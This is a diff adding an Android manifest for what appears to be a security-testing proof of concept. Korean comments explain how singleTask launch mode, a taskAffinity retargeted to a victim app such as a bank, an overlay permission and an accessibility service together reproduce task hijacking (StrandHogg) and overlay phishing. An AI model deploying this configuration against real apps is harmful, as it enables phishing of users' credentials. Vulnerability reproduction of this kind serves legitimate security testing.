@@ -1,0 +1,72 @@
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <!--
+        오버레이 취약점 PoC 를 위한 권한.
+
+        SYSTEM_ALERT_WINDOW:
+          다른 앱 위에 그리기(Draw over other apps) 권한. 이 권한이 있어야
+          WindowManager 로 TYPE_APPLICATION_OVERLAY 타입의 뷰를 다른 앱 화면
+          위에 띄울 수 있다. 오버레이 피싱(overlay attack) 재현의 핵심 조건이다.
+          런타임에 Settings.canDrawOverlays() 로 실제 허용 여부를 다시 확인한다.
+    -->
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+
+    <application
+        android:allowBackup="true"
+        android:icon="@mipmap/ic_launcher"
+        android:label="@string/app_name"
+        android:roundIcon="@mipmap/ic_launcher_round"
+        android:supportsRtl="true"
+        android:theme="@style/Theme.TaskHijackPoC">
+
+        <!--
+            Task Hijacking(StrandHogg) PoC 핵심 설정
+
+            1) android:launchMode="singleTask"
+               런처 액티비티를 singleTask 로 지정하여 태스크 재배치(reparenting)에
+               노출되도록 한다. 이것이 취약점 재현의 핵심 조건이다.
+
+            2) android:taskAffinity
+               아래 값은 임의(placeholder) 값이다. 실제 점검 시에는 이 값을
+               탈취 대상 앱의 패키지명(예: com.victim.bank)으로 변경하면 된다.
+        -->
+        <activity
+            android:name=".MainActivity"
+            android:exported="true"
+            android:taskAffinity="com.taskhijack.poc.placeholder">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <!--
+            오버레이 PoC 용 접근성 서비스.
+
+            역할:
+              점검 대상 앱(target package)이 포그라운드로 올라오는 순간을
+              AccessibilityEvent(TYPE_WINDOW_STATE_CHANGED)로 감지하여, 그 위에
+              오버레이 화면을 띄운다. 대상 앱이 HIDE_OVERLAY_WINDOWS +
+              getWindow().setHideOverlayWindows(true) 방어를 적용하지 않았을 때
+              오버레이가 그대로 노출됨을 증명하기 위한 구성이다.
+
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE"
+              시스템만 이 서비스를 바인딩할 수 있도록 강제하는 필수 권한이다.
+        -->
+        <service
+            android:name=".OverlayAccessibilityService"
+            android:enabled="true"
+            android:exported="false"
+            android:label="@string/accessibility_service_label"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_service_config" />
+        </service>
+    </application>
+
+</manifest>
